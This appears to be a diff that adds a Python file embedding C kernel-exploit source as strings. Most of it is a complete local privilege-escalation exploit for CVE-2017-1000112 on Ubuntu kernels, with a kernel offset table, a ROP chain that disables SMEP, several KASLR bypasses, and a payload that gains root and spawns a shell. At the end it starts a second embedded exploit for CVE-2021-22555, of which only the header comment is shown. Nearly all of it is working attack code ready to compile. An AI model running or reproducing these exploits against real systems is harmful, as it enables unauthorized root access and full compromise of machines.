+	{ "xenial", "4.8.0-58-lowlatency", 0xa6ef0, 0xa7300, 0x8d, 0x1b063d, 0x11c867, 0x1b310, 0x44341a, 0xda438, 0x7c8f3, 0x130387, 0x64910, 0x4b800 },
+};
+
+// Used to get root privileges
+#define COMMIT_CREDS			(KERNEL_BASE + kernels[kernel].commit_creds)
+#define PREPARE_KERNEL_CRED		(KERNEL_BASE + kernels[kernel].prepare_kernel_cred)
+
+// Used when ENABLE_SMEP_BYPASS is enabled (1)
+#define XCHG_EAX_ESP_RET		(KERNEL_BASE + kernels[kernel].xchg_eax_esp_ret)
+#define POP_RDI_RET			(KERNEL_BASE + kernels[kernel].pop_rdi_ret)
+#define MOV_DWORD_PTR_RDI_EAX_RET	(KERNEL_BASE + kernels[kernel].mov_dword_ptr_rdi_eax_ret)
+#define MOV_RAX_CR4_RET			(KERNEL_BASE + kernels[kernel].mov_rax_cr4_ret)
+#define NEG_RAX_RET			(KERNEL_BASE + kernels[kernel].neg_rax_ret)
+#define POP_RCX_RET			(KERNEL_BASE + kernels[kernel].pop_rcx_ret)
+#define OR_RAX_RCX_RET			(KERNEL_BASE + kernels[kernel].or_rax_rcx_ret)
+#define XCHG_EAX_EDI_RET		(KERNEL_BASE + kernels[kernel].xchg_eax_edi_ret)
+#define MOV_CR4_RDI_RET			(KERNEL_BASE + kernels[kernel].mov_cr4_rdi_ret)
+#define JMP_RCX				(KERNEL_BASE + kernels[kernel].jmp_rcx)
+
+// * * * * * * * * * * * * * * * Getting root * * * * * * * * * * * * * * * *
+
+typedef unsigned long __attribute__((regparm(3))) (*_commit_creds)(unsigned long cred);
+typedef unsigned long __attribute__((regparm(3))) (*_prepare_kernel_cred)(unsigned long cred);
+
+void get_root(void) {
+	((_commit_creds)(COMMIT_CREDS))(
+	    ((_prepare_kernel_cred)(PREPARE_KERNEL_CRED))(0));
+}
+
+// * * * * * * * * * * * * * * * * SMEP bypass * * * * * * * * * * * * * * * *
+
+uint64_t saved_esp;
+
+// Unfortunately GCC does not support `__atribute__((naked))` on x86, which
+// can be used to omit a function's prologue, so I had to use this weird
+// wrapper hack as a workaround. Note: Clang does support it, which means it
+// has better support of GCC attributes than GCC itself. Funny.
+void wrapper() {
+	asm volatile ("					\n\
+	payload:					\n\
+		movq %%rbp, %%rax			\n\
+		movq $0xffffffff00000000, %%rdx		\n\
+		andq %%rdx, %%rax			\n\
+		movq %0, %%rdx				\n\
+		addq %%rdx, %%rax			\n\
+		movq %%rax, %%rsp			\n\
+		call get_root				\n\
+		ret					\n\
+	" : : "m"(saved_esp) : );
+}
+
+void payload();
+
+#define CHAIN_SAVE_ESP				\
+	*stack++ = POP_RDI_RET;			\
+	*stack++ = (uint64_t)&saved_esp;	\
+	*stack++ = MOV_DWORD_PTR_RDI_EAX_RET;
+
+#define SMEP_MASK 0x100000
+
+#define CHAIN_DISABLE_SMEP			\
+	*stack++ = MOV_RAX_CR4_RET;		\
+	*stack++ = NEG_RAX_RET;			\
+	*stack++ = POP_RCX_RET;			\
+	*stack++ = SMEP_MASK;			\
+	*stack++ = OR_RAX_RCX_RET;		\
+	*stack++ = NEG_RAX_RET;			\
+	*stack++ = XCHG_EAX_EDI_RET;		\
+	*stack++ = MOV_CR4_RDI_RET;
+
+#define CHAIN_JMP_PAYLOAD                     \
+	*stack++ = POP_RCX_RET;               \
+	*stack++ = (uint64_t)&payload;        \
+	*stack++ = JMP_RCX;
+
+void mmap_stack() {
+	uint64_t stack_aligned, stack_addr;
+	int page_size, stack_size, stack_offset;
+	uint64_t* stack;
+
+	page_size = getpagesize();
+
+	stack_aligned = (XCHG_EAX_ESP_RET & 0x00000000fffffffful) & ~(page_size - 1);
+	stack_addr = stack_aligned - page_size * 4;
+	stack_size = page_size * 8;
+	stack_offset = XCHG_EAX_ESP_RET % page_size;
+
+	stack = mmap((void*)stack_addr, stack_size, PROT_READ | PROT_WRITE,
+			MAP_FIXED | MAP_ANONYMOUS | MAP_PRIVATE, -1, 0);
+	if (stack == MAP_FAILED || stack != (void*)stack_addr) {
+		dprintf("[-] mmap(): %m\n");
+		exit(EXIT_FAILURE);
+	}
+
+	stack = (uint64_t*)((char*)stack_aligned + stack_offset);
+
+	CHAIN_SAVE_ESP;
+	CHAIN_DISABLE_SMEP;
+	CHAIN_JMP_PAYLOAD;
+}
+
+// * * * * * * * * * * * * * * Kernel structs * * * * * * * * * * * * * * * *
+
+// defined in: include/linux/skbuff.h
+struct ubuf_info {
+	uint64_t callback;	// void (*callback)(struct ubuf_info *, bool)
+	uint64_t ctx;		// void *
+	uint64_t desc;		// unsigned long
+};
+
+// defined in: include/linux/skbuff.h
+struct skb_shared_info {
+	uint8_t nr_frags;	// unsigned char
+	uint8_t tx_flags;	// __u8
+	uint16_t gso_size;	// unsigned short
+	uint16_t gso_segs;	// unsigned short
+	uint16_t gso_type;	// unsigned short
+	uint64_t frag_list;	// struct sk_buff *
+	uint64_t hwtstamps;	// struct skb_shared_hwtstamps
+	uint32_t tskey;		// u32
+	uint32_t ip6_frag_id;	// __be32
+	uint32_t dataref;	// atomic_t
+	uint64_t destructor_arg; // void *
+	uint8_t frags[16][17];	// skb_frag_t frags[MAX_SKB_FRAGS];
+};
+
+// * * * * * * * * * * * * * * * Trigger * * * * * * * * * * * * * * * * * *
+
+struct ubuf_info ui;
+
+void init_skb_buffer(char* buffer, unsigned long func) {
+	struct skb_shared_info* ssi = (struct skb_shared_info*)buffer;
+	memset(ssi, 0, sizeof(*ssi));
+
+	ssi->tx_flags = 0xff;
+	ssi->destructor_arg = (uint64_t)&ui;
+	ssi->nr_frags = 0;
+	ssi->frag_list = 0;
+
+	ui.callback = func;
+}
+
+#define SHINFO_OFFSET 3164
+
+void oob_execute(unsigned long payload) {
+	char buffer[4096];
+	memset(&buffer[0], 0x42, 4096);
+	init_skb_buffer(&buffer[SHINFO_OFFSET], payload);
+
+	int s = socket(PF_INET, SOCK_DGRAM, 0);
+	if (s == -1) {
+		dprintf("[-] socket(): %m\n");
+		exit(EXIT_FAILURE);
+	}
+
+	struct sockaddr_in addr;
+	memset(&addr, 0, sizeof(addr));
+	addr.sin_family = AF_INET;
+	addr.sin_port = htons(8000);
+	addr.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+
+	if (connect(s, (void*)&addr, sizeof(addr))) {
+		dprintf("[-] connect(): %m\n");
+		exit(EXIT_FAILURE);
+	}
+
+	int size = SHINFO_OFFSET + sizeof(struct skb_shared_info);
+	int rv = send(s, buffer, size, MSG_MORE);
+	if (rv != size) {
+		dprintf("[-] send(): %m\n");
+		exit(EXIT_FAILURE);
+	}
+
+	int val = 1;
+	rv = setsockopt(s, SOL_SOCKET, SO_NO_CHECK, &val, sizeof(val));
+	if (rv != 0) {
+		dprintf("[-] setsockopt(SO_NO_CHECK): %m\n");
+		exit(EXIT_FAILURE);
+	}
+
+	send(s, buffer, 1, 0);
+
+	close(s);
+}
+
+// * * * * * * * * * * * * * * * * * Detect * * * * * * * * * * * * * * * * *
+
+#define CHUNK_SIZE 1024
+
+int read_file(const char* file, char* buffer, int max_length) {
+	int f = open(file, O_RDONLY);
+	if (f == -1)
+		return -1;
+	int bytes_read = 0;
+	while (1) {
+		int bytes_to_read = CHUNK_SIZE;
+		if (bytes_to_read > max_length - bytes_read)
+			bytes_to_read = max_length - bytes_read;
+		int rv = read(f, &buffer[bytes_read], bytes_to_read);
+		if (rv == -1)
+			return -1;
+		bytes_read += rv;
+		if (rv == 0)
+			return bytes_read;
+	}
+}
+
+void check_env() {
+	struct stat st;
+
+	if (stat("/dev/grsec", &st) == 0) {
+		dprintf("[!] Warning: grsec is in use\n");
+	}
+
+	if (stat("/proc/sys/lkrg", &st) == 0) {
+		dprintf("[!] Warning: lkrg is in use\n");
+	}
+}
+
+#define LSB_RELEASE_LENGTH 1024
+
+void get_distro_codename(char* output, int max_length) {
+	char buffer[LSB_RELEASE_LENGTH];
+	char* path = "/etc/lsb-release";
+	int length = read_file(path, &buffer[0], LSB_RELEASE_LENGTH);
+	if (length == -1) {
+               dprintf("[-] open/read(%s): %m\n", path);
+               exit(EXIT_FAILURE);
+	}
+	const char *needle = "DISTRIB_CODENAME=";
+	int needle_length = strlen(needle);
+	char* found = memmem(&buffer[0], length, needle, needle_length);
+	if (found == NULL) {
+		dprintf("[-] couldn't find DISTRIB_CODENAME in /etc/lsb-release\n");
+		exit(EXIT_FAILURE);
+	}
+	int i;
+	for (i = 0; found[needle_length + i] != '\n'; i++) {
+		if (i >= max_length) {
+			exit(EXIT_FAILURE);
+		}
+		if ((found - &buffer[0]) + needle_length + i >= length) {
+			exit(EXIT_FAILURE);
+		}
+		output[i] = found[needle_length + i];
+	}
+}
+
+struct utsname get_kernel_version() {
+	struct utsname u;
+	int rv = uname(&u);
+	if (rv != 0) {
+		dprintf("[-] uname()\n");
+		exit(EXIT_FAILURE);
+	}
+	return u;
+}
+
+#define ARRAY_SIZE(x) (sizeof(x) / sizeof((x)[0]))
+
+#define DISTRO_CODENAME_LENGTH 64
+
+void detect_versions() {
+	char codename[DISTRO_CODENAME_LENGTH];
+	struct utsname u;
+
+	u = get_kernel_version();
+
+	if (strstr(u.machine, "64") == NULL) {
+		dprintf("[-] system is not using a 64-bit kernel\n");
+		exit(EXIT_FAILURE);
+	}
+
+	if (strstr(u.version, "-Ubuntu") == NULL) {
+		dprintf("[-] system is not using an Ubuntu kernel\n");
+		exit(EXIT_FAILURE);
+	}
+
+	if (strstr(u.version, "14.04.1")) {
+		strcpy(&codename[0], "trusty");
+	} else if (strstr(u.version, "16.04.1")) {
+		strcpy(&codename[0], "xenial");
+	} else {
+		get_distro_codename(&codename[0], DISTRO_CODENAME_LENGTH);
+
+		// Linux Mint kernel release mappings
+		if (!strcmp(&codename[0], "qiana"))
+			strcpy(&codename[0], "trusty");
+		if (!strcmp(&codename[0], "rebecca"))
+			strcpy(&codename[0], "trusty");
+		if (!strcmp(&codename[0], "rafaela"))
+			strcpy(&codename[0], "trusty");
+		if (!strcmp(&codename[0], "rosa"))
+			strcpy(&codename[0], "trusty");
+		if (!strcmp(&codename[0], "sarah"))
+			strcpy(&codename[0], "xenial");
+		if (!strcmp(&codename[0], "serena"))
+			strcpy(&codename[0], "xenial");
+		if (!strcmp(&codename[0], "sonya"))
+			strcpy(&codename[0], "xenial");
+	}
+
+	int i;
+	for (i = 0; i < ARRAY_SIZE(kernels); i++) {
+		if (strcmp(&codename[0], kernels[i].distro) == 0 &&
+		    strcmp(u.release, kernels[i].version) == 0) {
+			dprintf("[.] kernel version '%s' detected\n", kernels[i].version);
+			kernel = i;
+			return;
+		}
+	}
+
+	dprintf("[-] kernel version '%s' not recognized\n", u.release);
+	exit(EXIT_FAILURE);
+}
+
+#define PROC_CPUINFO_LENGTH 4096
+
+// 0 - nothing, 1 - SMEP, 2 - SMAP, 3 - SMEP & SMAP
+int smap_smep_enabled() {
+	char buffer[PROC_CPUINFO_LENGTH];
+	char* path = "/proc/cpuinfo";
+	int length = read_file(path, &buffer[0], PROC_CPUINFO_LENGTH);
+	if (length == -1) {
+		dprintf("[-] open/read(%s): %m\n", path);
+		exit(EXIT_FAILURE);
+	}
+	int rv = 0;
+	char* found = memmem(&buffer[0], length, "smep", 4);
+	if (found != NULL)
+		rv += 1;
+	found = memmem(&buffer[0], length, "smap", 4);
+	if (found != NULL)
+		rv += 2;
+	return rv;
+}
+
+void check_smep_smap() {
+	int rv = smap_smep_enabled();
+	if (rv >= 2) {
+		dprintf("[-] SMAP detected, no bypass available\n");
+		exit(EXIT_FAILURE);
+	}
+#if !ENABLE_SMEP_BYPASS
+	if (rv >= 1) {
+		dprintf("[-] SMEP detected, use ENABLE_SMEP_BYPASS\n");
+		exit(EXIT_FAILURE);
+	}
+#endif
+}
+
+// * * * * * * * * * * * * * * syslog KASLR bypass * * * * * * * * * * * * * *
+
+#if ENABLE_KASLR_BYPASS_SYSLOG
+#define SYSLOG_ACTION_READ_ALL 3
+#define SYSLOG_ACTION_SIZE_BUFFER 10
+
+int mmap_syslog(char** buffer, int* size) {
+	*size = klogctl(SYSLOG_ACTION_SIZE_BUFFER, 0, 0);
+	if (*size == -1) {
+		dprintf("[-] klogctl(SYSLOG_ACTION_SIZE_BUFFER): %m\n");
+		return 0;
+	}
+
+	*size = (*size / getpagesize() + 1) * getpagesize();
+	*buffer = (char*)mmap(NULL, *size, PROT_READ | PROT_WRITE,
+				   MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+
+	*size = klogctl(SYSLOG_ACTION_READ_ALL, &((*buffer)[0]), *size);
+	if (*size == -1) {
+		dprintf("[-] klogctl(SYSLOG_ACTION_READ_ALL): %m\n");
+		return 0;
+	}
+
+	return 1;
+}
+
+unsigned long get_kernel_addr_trusty(char* buffer, int size) {
+	const char* needle1 = "Freeing unused";
+	char* substr = (char*)memmem(&buffer[0], size, needle1, strlen(needle1));
+	if (substr == NULL)
+		return 0;
+
+	int start = 0;
+	int end = 0;
+	for (end = start; substr[end] != '-'; end++);
+
+	const char* needle2 = "ffffff";
+	substr = (char*)memmem(&substr[start], end - start, needle2, strlen(needle2));
+	if (substr == NULL)
+		return 0;
+
+	char* endptr = &substr[16];
+	unsigned long addr = strtoul(&substr[0], &endptr, 16);
+
+	addr &= 0xffffffffff000000ul;
+
+	if (addr > KERNEL_BASE_MIN && addr < KERNEL_BASE_MAX)
+		return addr;
+
+	return 0;
+}
+
+unsigned long get_kernel_addr_xenial(char* buffer, int size) {
+	const char* needle1 = "Freeing unused";
+	char* substr = (char*)memmem(&buffer[0], size, needle1, strlen(needle1));
+	if (substr == NULL)
+		return 0;
+
+	int start = 0;
+	int end = 0;
+	for (start = 0; substr[start] != '-'; start++);
+	for (end = start; substr[end] != '\n'; end++);
+
+	const char* needle2 = "ffffff";
+	substr = (char*)memmem(&substr[start], end - start, needle2, strlen(needle2));
+	if (substr == NULL)
+		return 0;
+
+	char* endptr = &substr[16];
+	unsigned long addr = strtoul(&substr[0], &endptr, 16);
+
+	addr &= 0xfffffffffff00000ul;
+	addr -= 0x1000000ul;
+
+	if (addr > KERNEL_BASE_MIN && addr < KERNEL_BASE_MAX)
+		return addr;
+
+	return 0;
+}
+
+unsigned long get_kernel_addr_syslog() {
+	unsigned long addr = 0;
+	char* syslog;
+	int size;
+
+	dprintf("[.] trying syslog...\n");
+
+	if (!mmap_syslog(&syslog, &size))
+		return 0;
+
+	if (strcmp("trusty", kernels[kernel].distro) == 0)
+		addr = get_kernel_addr_trusty(syslog, size);
+	if (strcmp("xenial", kernels[kernel].distro) == 0)
+		addr = get_kernel_addr_xenial(syslog, size);
+
+	if (!addr)
+		dprintf("[-] kernel base not found in syslog\n");
+
+	return addr;
+}
+#endif
+
+// * * * * * * * * * * * * * * kallsyms KASLR bypass * * * * * * * * * * * * * *
+// https://grsecurity.net/~spender/exploits/exploit.txt
+
+#if ENABLE_KASLR_BYPASS_KALLSYMS
+unsigned long get_kernel_addr_kallsyms() {
+	FILE *f;
+	unsigned long addr = 0;
+	char dummy;
+	char sname[256];
+	char* name = "startup_64";
+	char* path = "/proc/kallsyms";
+
+	dprintf("[.] trying %s...\n", path);
+	f = fopen(path, "r");
+	if (f == NULL) {
+		dprintf("[-] open/read(%s): %m\n", path);
+		return 0;
+	}
+
+	int ret = 0;
+	while (ret != EOF) {
+		ret = fscanf(f, "%p %c %s\n", (void **)&addr, &dummy, sname);
+		if (ret == 0) {
+			fscanf(f, "%s\n", sname);
+			continue;
+		}
+		if (!strcmp(name, sname)) {
+			fclose(f);
+			return addr;
+		}
+	}
+
+	fclose(f);
+	dprintf("[-] kernel base not found in %s\n", path);
+	return 0;
+}
+#endif
+
+// * * * * * * * * * * * perf_event_open KASLR bypass * * * * * * * * * * *
+// https://blog.lizzie.io/kaslr-and-perf.html
+
+#if ENABLE_KASLR_BYPASS_PERF
+int perf_event_open(struct perf_event_attr *attr, pid_t pid, int cpu, int group_fd, unsigned long flags)
+{
+	return syscall(SYS_perf_event_open, attr, pid, cpu, group_fd, flags);
+}
+
+unsigned long get_kernel_addr_perf() {
+	int fd;
+	pid_t child;
+
+	dprintf("[.] trying perf_event_open sampling...\n");
+
+	child = fork();
+
+	if (child == -1) {
+		dprintf("[-] fork() failed: %m\n");
+		return 0;
+	}
+
+	if (child == 0) {
+		struct utsname self = {0};
+		while (1) uname(&self);
+		return 0;
+	}
+
+	struct perf_event_attr event = {
+		.type = PERF_TYPE_SOFTWARE,
+		.config = PERF_COUNT_SW_TASK_CLOCK,
+		.size = sizeof(struct perf_event_attr),
+		.disabled = 1,
+		.exclude_user = 1,
+		.exclude_hv = 1,
+		.sample_type = PERF_SAMPLE_IP,
+		.sample_period = 10,
+		.precise_ip = 1
+	};
+
+	fd = perf_event_open(&event, child, -1, -1, 0);
+
+	if (fd < 0) {
+		dprintf("[-] syscall(SYS_perf_event_open): %m\n");
+		if (child) kill(child, SIGKILL);
+		if (fd > 0) close(fd);
+		return 0;
+	}
+
+	uint64_t page_size = getpagesize();
+	struct perf_event_mmap_page *meta_page = NULL;
+	meta_page = mmap(NULL, (page_size * 2), PROT_READ | PROT_WRITE, MAP_SHARED, fd, 0);
+
+	if (meta_page == MAP_FAILED) {
+		dprintf("[-] mmap() failed: %m\n");
+		if (child) kill(child, SIGKILL);
+		if (fd > 0) close(fd);
+		return 0;
+	}
+
+	if (ioctl(fd, PERF_EVENT_IOC_ENABLE)) {
+		dprintf("[-] ioctl failed: %m\n");
+		if (child) kill(child, SIGKILL);
+		if (fd > 0) close(fd);
+		return 0;
+	}
+	char *data_page = ((char *) meta_page) + page_size;
+
+	size_t progress = 0;
+	uint64_t last_head = 0;
+	size_t num_samples = 0;
+	unsigned long min_addr = ~0;
+	while (num_samples < 100) {
+		/* is reading from the meta_page racy? no idea */
+		while (meta_page->data_head == last_head);;
+		last_head = meta_page->data_head;
+
+		while (progress < last_head) {
+			struct __attribute__((packed)) sample {
+				struct perf_event_header header;
+				uint64_t ip;
+			} *here = (struct sample *) (data_page + progress % page_size);
+			switch (here->header.type) {
+			case PERF_RECORD_SAMPLE:
+				num_samples++;
+				if (here->header.size < sizeof(*here)) {
+					dprintf("[-] size too small.\n");
+					if (child) kill(child, SIGKILL);
+					if (fd > 0) close(fd);
+					return 0;
+				}
+
+				uint64_t prefix;
+				if (strstr(kernels[kernel].version, "4.8.0-")) {
+					prefix = here->ip & ~0xfffff;
+				} else {
+					prefix = here->ip & ~0xffffff;
+				}
+
+				if (prefix < min_addr) min_addr = prefix;
+				break;
+			case PERF_RECORD_THROTTLE:
+			case PERF_RECORD_UNTHROTTLE:
+			case PERF_RECORD_LOST:
+				break;
+			default:
+				dprintf("[-] unexpected perf event: %x\n", here->header.type);
+				if (child) kill(child, SIGKILL);
+				if (fd > 0) close(fd);
+				return 0;
+			}
+			progress += here->header.size;
+		}
+		/* tell the kernel we read it. */
+		meta_page->data_tail = last_head;
+	}
+
+	if (child) kill(child, SIGKILL);
+	if (fd > 0) close(fd);
+	return min_addr;
+}
+#endif
+
+
+// * * * * * * * * * Kernel ELF Notes Xen Entry KASLR bypass * * * * * * * * * *
+// https://github.com/Nassim-Asrir/ZDI-24-020/blob/a267e27f5868a975e767794cf77b3092acff4a26/exploit.c#L421
+
+#if ENABLE_KASLR_BYPASS_XEN_ENTRY
+unsigned long get_kernel_addr_xen_entry() {
+	int fd;
+	unsigned int namesz, descsz, type, pad;
+	char name[256];
+	char desc[256];
+	unsigned long addr = 0;
+
+	dprintf("[.] trying /sys/kernel/notes ...\n");
+
+	fd = open("/sys/kernel/notes", O_RDONLY);
+
+	if (fd < 0) {
+		dprintf("[-] open(/sys/kernel/notes): %m");
+		close(fd);
+		return 0;
+	}
+
+	while (1) {
+		if (read(fd, &namesz, sizeof namesz) != sizeof namesz)
+			break;
+
+		if (namesz == 0)
+			continue;
+
+		if (namesz > sizeof name)
+			break;
+
+		if (read(fd, &descsz, sizeof descsz) != sizeof descsz)
+			break;
+
+		if (descsz == 0)
+			continue;
+
+		if (descsz > sizeof desc)
+			break;
+
+		if (read(fd, &type, sizeof type) != sizeof type)
+			break;
+
+		if (read(fd, &name, namesz) < 0)
+			break;
+
+		if (read(fd, &desc, descsz) < 0)
+			break;
+
+		/* we're only interested in Xen pointers */
+		if (strcmp(name, "Xen") == 0 && type == 2 && descsz == sizeof(char *)) {
+			addr = *(unsigned long *)&desc;
+			// dprintf("[.] leaked hypercall_page address: %lx\n", addr);
+			break;
+		}
+
+		pad = 4 - ((namesz + descsz) % 4);
+		if (pad < 4)
+			if (read(fd, &name, pad) < 0)
+				break;
+	}
+
+	close(fd);
+
+	if (!addr) {
+		dprintf("[-] Could not find Xen address in kernel ELF notes\n");
+		return 0;
+	}
+
+	addr &= 0xfffffffffff00000ul;
+
+	if (addr >= KERNEL_BASE_MIN && addr <= KERNEL_BASE_MAX)
+		return addr;
+
+	dprintf("[-] Invalid Xen address in ELF notes: %lx\n", addr);
+
+	return 0;
+}
+#endif
+
+// * * * * * * * * * * * * * * mincore KASLR bypass * * * * * * * * * * * * * *
+// https://bugs.chromium.org/p/project-zero/issues/detail?id=1431
+
+#if ENABLE_KASLR_BYPASS_MINCORE
+unsigned long get_kernel_addr_mincore() {
+	unsigned char buf[getpagesize() / sizeof(unsigned char)];
+	unsigned long iterations = 20000000;
+	unsigned long addr = 0;
+
+	dprintf("[.] trying mincore info leak...\n");
+
+	if (strstr(kernels[kernel].version, "4.8.0-")) {
+		dprintf("[-] target kernel does not permit mincore info leak\n");
+		return 0;
+	}
+
+	/* A MAP_ANONYMOUS | MAP_HUGETLB mapping */
+	if (mmap((void*)0x66000000, 0x20000000000, PROT_NONE,
+		MAP_SHARED | MAP_ANONYMOUS | MAP_HUGETLB | MAP_NORESERVE, -1, 0) == MAP_FAILED) {
+		dprintf("[-] mmap: %m()\n");
+		return 0;
+	}
+
+	int i;
+	for (i = 0; i <= iterations; i++) {
+		/* Touch a mishandle with this type mapping */
+		if (mincore((void*)0x86000000, 0x1000000, buf)) {
+			dprintf("[-] mincore(): %m\n");
+			return 0;
+		}
+
+		int n;
+		for (n = 0; n < getpagesize() / sizeof(unsigned char); n++) {
+			addr = *(unsigned long*)(&buf[n]);
+			/* Kernel address space */
+			if (addr > KERNEL_BASE_MIN && addr < KERNEL_BASE_MAX) {
+				addr &= 0xffffffffff000000ul;
+
+				if (munmap((void*)0x66000000, 0x20000000000))
+					dprintf("[-] munmap(): %m\n");
+				return addr;
+			}
+		}
+	}
+
+	if (munmap((void*)0x66000000, 0x20000000000))
+		dprintf("[-] munmap(): %m\n");
+
+	dprintf("[-] kernel base not found in mincore info leak\n");
+	return 0;
+}
+#endif
+
+// * * * * * * * * * * * * * * KASLR bypasses * * * * * * * * * * * * * * * *
+
+unsigned long get_kernel_addr() {
+	unsigned long addr = 0;
+
+#if ENABLE_KASLR_BYPASS_KALLSYMS
+	addr = get_kernel_addr_kallsyms();
+	if (addr) return addr;
+#endif
+
+#if ENABLE_KASLR_BYPASS_SYSLOG
+	addr = get_kernel_addr_syslog();
+	if (addr) return addr;
+#endif
+
+#if ENABLE_KASLR_BYPASS_PERF
+	addr = get_kernel_addr_perf();
+	if (addr) return addr;
+#endif
+
+#if ENABLE_KASLR_BYPASS_XEN_ENTRY
+	addr = get_kernel_addr_xen_entry();
+	if (addr) return addr;
+#endif
+
+#if ENABLE_KASLR_BYPASS_MINCORE
+	addr = get_kernel_addr_mincore();
+	if (addr) return addr;
+#endif
+
+	dprintf("[-] KASLR bypass failed\n");
+	exit(EXIT_FAILURE);
+
+	return 0;
+}
+
+// * * * * * * * * * * * * * * * * * Main * * * * * * * * * * * * * * * * * *
+
+static int write_file(const char* file, const char* what, ...) {
+	char buf[1024];
+	va_list args;
+	va_start(args, what);
+	vsnprintf(buf, sizeof(buf), what, args);
+	va_end(args);
+	buf[sizeof(buf) - 1] = 0;
+	int len = strlen(buf);
+
+	int fd = open(file, O_WRONLY | O_CLOEXEC);
+	if (fd == -1)
+		return 0;
+	if (write(fd, buf, len) != len) {
+		close(fd);
+		return 0;
+	}
+	close(fd);
+	return 1;
+}
+
+void setup_sandbox() {
+	int real_uid = getuid();
+	int real_gid = getgid();
+
+	if (unshare(CLONE_NEWUSER) != 0) {
+		dprintf("[!] unprivileged user namespaces are not available\n");
+		dprintf("[-] unshare(CLONE_NEWUSER): %m\n");
+		exit(EXIT_FAILURE);
+	}
+	if (unshare(CLONE_NEWNET) != 0) {
+		dprintf("[-] unshare(CLONE_NEWNET): %m\n");
+		exit(EXIT_FAILURE);
+	}
+
+	if (!write_file("/proc/self/setgroups", "deny")) {
+		dprintf("[-] write_file(/proc/self/set_groups)\n");
+		exit(EXIT_FAILURE);
+	}
+	if (!write_file("/proc/self/uid_map", "0 %d 1\n", real_uid)) {
+		dprintf("[-] write_file(/proc/self/uid_map)\n");
+		exit(EXIT_FAILURE);
+	}
+	if (!write_file("/proc/self/gid_map", "0 %d 1\n", real_gid)) {
+		dprintf("[-] write_file(/proc/self/gid_map)\n");
+		exit(EXIT_FAILURE);
+	}
+
+	cpu_set_t my_set;
+	CPU_ZERO(&my_set);
+	CPU_SET(0, &my_set);
+
+	if (sched_setaffinity(0, sizeof(my_set), &my_set) != 0) {
+		dprintf("[-] sched_setaffinity(): %m\n");
+		exit(EXIT_FAILURE);
+	}
+
+	if (system("/sbin/ifconfig lo mtu 1500") != 0) {
+		dprintf("[-] system(/sbin/ifconfig lo mtu 1500)\n");
+		exit(EXIT_FAILURE);
+	}
+	if (system("/sbin/ifconfig lo up") != 0) {
+		dprintf("[-] system(/sbin/ifconfig lo up)\n");
+		exit(EXIT_FAILURE);
+	}
+}
+
+void exec_shell() {
+	int fd;
+
+	fd = open("/proc/1/ns/net", O_RDONLY);
+	if (fd == -1) {
+		dprintf("[-] open(/proc/1/ns/net): %m\n");
+		exit(EXIT_FAILURE);
+	}
+
+	if (setns(fd, CLONE_NEWNET) == -1) {
+		dprintf("[-] error calling setns: %m\n");
+		exit(EXIT_FAILURE);
+	}
+
+	system(SHELL);
+}
+
+int is_root() {
+	// We can't simple check uid, since we're running inside a namespace
+	// with uid set to 0. Try opening /etc/shadow instead.
+	int fd = open("/etc/shadow", O_RDONLY);
+	if (fd == -1)
+		return 0;
+	close(fd);
+	return 1;
+}
+
+void check_root() {
+	dprintf("[.] checking if we got root\n");
+	if (!is_root()) {
+		dprintf("[-] something went wrong =(\n");
+		return;
+	}
+	dprintf("[+] got r00t ^_^\n");
+	exec_shell();
+}
+
+int main(int argc, char** argv) {
+	if (argc > 1) SHELL = argv[1];
+
+	dprintf("Linux Kernel UDP Fragmentation Offset (UFO) out-of-bounds write local root (CVE-2017-1000112)\n");
+
+	dprintf("[.] checking kernel version...\n");
+	detect_versions();
+	dprintf("[~] done, version looks good\n");
+
+#if ENABLE_SYSTEM_CHECKS
+	dprintf("[.] checking system...\n");
+	check_env();
+	check_smep_smap();
+	dprintf("[~] done, looks good\n");
+#endif
+
+	dprintf("[.] setting up namespace sandbox...\n");
+	setup_sandbox();
+	dprintf("[~] done, namespace sandbox set up\n");
+
+#if ENABLE_KASLR_BYPASS
+	dprintf("[.] KASLR bypass enabled, getting kernel base address...\n");
+	KERNEL_BASE = get_kernel_addr();
+	dprintf("[~] done, kernel base:   %lx\n", KERNEL_BASE);
+#endif
+
+	dprintf("[.] commit_creds:        %lx\n", COMMIT_CREDS);
+	dprintf("[.] prepare_kernel_cred: %lx\n", PREPARE_KERNEL_CRED);
+
+	unsigned long payload = (unsigned long)&get_root;
+
+#if ENABLE_SMEP_BYPASS
+	dprintf("[.] SMEP bypass enabled, mmapping fake stack...\n");
+	mmap_stack();
+	payload = XCHG_EAX_ESP_RET;
+	dprintf("[~] done, fake stack mmapped\n");
+#endif
+
+	dprintf("[.] executing payload %lx\n", payload);
+	oob_execute(payload);
+	dprintf("[~] done, should be root now\n");
+
+	check_root();
+
+	return 0;
+}
+'''
+
+# CVE_2021_22555_C
+# Sumber: bcoles/kernel-exploits CVE-2021-22555/exploit.c (theflow)
+CVE_2021_22555_C = r'''/*
+ * CVE-2021-22555: Turning \x00\x00 into 10000$
+ * by Andy Nguyen (theflow@)
+ *
+ * theflow@theflow:~$ gcc -m32 -static -o exploit -Wall exploit.c
+ * theflow@theflow:~$ ./exploit
+ * [+] Linux Privilege Escalation by theflow@ - 2021
+ *
+ * [+] STAGE 0: Initialization
+ * [*] Setting up namespace sandbox...
+ * [*] Initializing sockets and message queues...
+ *
+ * [+] STAGE 1: Memory corruption
+ * [*] Spraying primary messages...
+ * [*] Spraying secondary messages...
+ * [*] Creating holes in primary messages...
+ * [*] Triggering out-of-bounds write...
+ * [*] Searching for corrupted primary message...
+ * [+] fake_idx: ffc
+ * [+] real_idx: fc4
+ *
+ * [+] STAGE 2: SMAP bypass
+ * [*] Freeing real secondary message...
+ * [*] Spraying fake secondary messages...
+ * [*] Leaking adjacent secondary message...
+ * [+] kheap_addr: ffff91a49cb7f000
+ * [*] Freeing fake secondary messages...
+ * [*] Spraying fake secondary messages...
+ * [*] Leaking primary message...
+ * [+] kheap_addr: ffff91a49c7a0000
+ *
+ * [+] STAGE 3: KASLR bypass
+ * [*] Freeing fake secondary messages...
+ * [*] Spraying fake secondary messages...
+ * [*] Freeing sk_buff data buffer...
+ * [*] Spraying pipe_buffer objects...
+ * [*] Leaking and freeing pipe_buffer object...
+ * [+] anon_pipe_buf_ops: ffffffffa1e78380
+ * [+] kbase_addr: ffffffffa0e00000
+ *
+ * [+] STAGE 4: Kernel code execution
+ * [*] Spraying fake pipe_buffer objects...
+ * [*] Releasing pipe_buffer objects...
+ * [*] Checking for root...
+ * [+] Root privileges gained.
+ *
+ * [+] STAGE 5: Post-exploitation
